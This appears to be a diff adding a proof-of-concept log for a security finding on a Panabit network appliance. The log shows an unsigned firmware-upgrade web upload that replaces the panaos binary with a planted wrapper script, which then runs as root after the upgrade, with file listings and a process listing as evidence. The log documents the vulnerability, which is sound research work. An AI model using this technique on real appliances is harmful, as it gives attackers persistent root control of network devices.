@@ -1,0 +1,28 @@
+=== C3 confirm: POST /cgi-bin/system/ajax_sys_upload?action=upgrade_sys_yes&method=sys ===
+08:04:19
+{ "code": 0, "msg": "OK", "data": ""}
+HTTP/1.0 200 OK
+Content-Type:application/json;charset=gb2312
+08:04:50
+[success flag touched by ipe_monitor upgrade_system (ipe_monitor:226)]
+-rw-r--r-- 1 root root 0 Dec 29 08:04 /usr/ramdisk/tmp/sys_up_success
+[files in the persistent application partition /usr/panabit]
+-rwxr-xr-x 1 root root     265 Dec 29 08:04 /usr/panabit/bin/panaos
+-rwxr-xr-x 1 root root 3237072 Dec 29 08:04 /usr/panabit/bin/panaos.real
+-rw-r--r-- 1 root root      39 Dec 29 08:04 /usr/panabit/poc_upload_inf_rce_persistent.txt
+-rw-r--r-- 1 root root       4 Dec 29 08:04 /usr/panabit/urlencode
+[/usr/panabit/bin/panaos is now]
+#!/bin/sh
+# B08-25 PoC: attacker-controlled panaos installed through the unsigned web upload
+echo "$(date '+%F %T') attacker panaos wrapper executed: pid=$$ user=$(id -un) argv0=$0 args=$*" >> /tmp/poc_panaos_wrapper_rce.txt
+exec "$(dirname "$0")/panaos.real" "$@"
+[wrapper executed by ipectrl start inside upgrade_system]
+2026-12-29 08:04:23 attacker panaos wrapper executed: pid=19207 user=root argv0=/usr/ramdisk/bin/panaos args=
+[processes]
+19211     1 root     /usr/ramdisk/bin/panaos.real
+19216 19211 root     /usr/ramdisk/bin/panaos.real
+19246     1 root     /usr/ramdisk/bin/ipe_httpd -C /usr/panaetc/httpd.conf
+19247     1 root     /bin/sh /usr/ramdisk/bin/ipe_monitor
+[engine]
+cfgload=1
+exit=0
